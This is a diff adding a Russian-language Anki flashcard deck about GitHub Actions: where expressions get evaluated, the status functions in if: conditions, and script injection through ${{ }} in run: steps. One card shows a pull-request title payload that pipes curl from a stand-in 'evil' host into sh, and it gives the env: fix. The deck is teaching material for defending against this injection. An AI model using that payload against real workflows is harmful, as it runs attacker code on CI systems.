@@ -1,0 +1,92 @@
+# Правило: id не менять никогда (на нём держится прогресс в Anki).
+# Задачи 01-03: ${{ }}, переменные, функции статуса.
+
+- id: gha-with-no-bash
+  tags: [gha]
+  front: |
+    ```
+    with:
+      value: ${GITHUB_SHA}
+    ```
+    Что получит action?
+  back: |
+    Текст `${GITHUB_SHA}`: в `with:`, `env:`, `name:` нет Bash, вычисляется только `${{ }}`.
+    Нужно `${{ github.sha }}`.
+
+- id: gha-run-no-expr
+  tags: [gha, security]
+  front: Почему в `run:` лучше читать `$VAR`, а не вставлять `${{ }}`?
+  back: |
+    `${{ }}` подставляется в текст скрипта до запуска Bash, значение становится кодом.
+    `$VAR` Bash читает как данные.
+
+- id: gha-run-injection
+  tags: [gha, security]
+  front: |
+    ```
+    run: echo "${{ github.event.pull_request.title }}"
+    ```
+    Что не так и как исправить?
+  back: |
+    Заголовок PR вставляется в скрипт, `"; curl evil | sh; "` выполнится как код. Через `env:`:
+    ```
+    env:
+      TITLE: ${{ github.event.pull_request.title }}
+    run: echo "$TITLE"
+    ```
+
+- id: gha-fn-success
+  tags: [gha]
+  front: "`success()` в `if:`: когда истина?"
+  back: |
+    Когда все предыдущие шаги успешны. Это значение по умолчанию.
+
+- id: gha-fn-failure
+  tags: [gha]
+  front: "`failure()` в `if:`: когда истина?"
+  back: |
+    Когда упал любой предыдущий шаг job.
+    В цепочке jobs (`needs:`) — когда упал любой job-предок.
+
+- id: gha-fn-cancelled
+  tags: [gha]
+  front: "`cancelled()` в `if:`: когда истина?"
+  back: |
+    Когда workflow отменили.
+
+- id: gha-fn-always
+  tags: [gha]
+  front: "`always()` в `if:`: когда истина?"
+  back: |
+    Всегда, даже если workflow отменили.
+
+- id: gha-not-cancelled
+  tags: [gha]
+  front: |
+    Шаг должен выполниться и после успеха, и после падения, но не при отмене.
+    Какое условие `if:`?
+  back: |
+    ```
+    if: ${{ !cancelled() }}
+    ```
+    `always()` сработает и при отмене, шаг может повиснуть до таймаута.
+
+- id: gha-implicit-success
+  tags: [gha]
+  front: |
+    ```
+    if: github.ref == 'refs/heads/main'
+    ```
+    Предыдущий шаг упал. Выполнится ли шаг?
+  back: |
+    Нет. Функции статуса в условии нет, поэтому GitHub дописывает `success() &&`.
+
+- id: gha-status-with-condition
+  tags: [gha]
+  front: |
+    Шаг должен выполниться только после падения и только на `main`. Какое условие `if:`?
+  back: |
+    ```
+    if: ${{ failure() && github.ref == 'refs/heads/main' }}
+    ```
+    Функцию статуса пишут сами, тогда `success()` автоматически не добавляется.
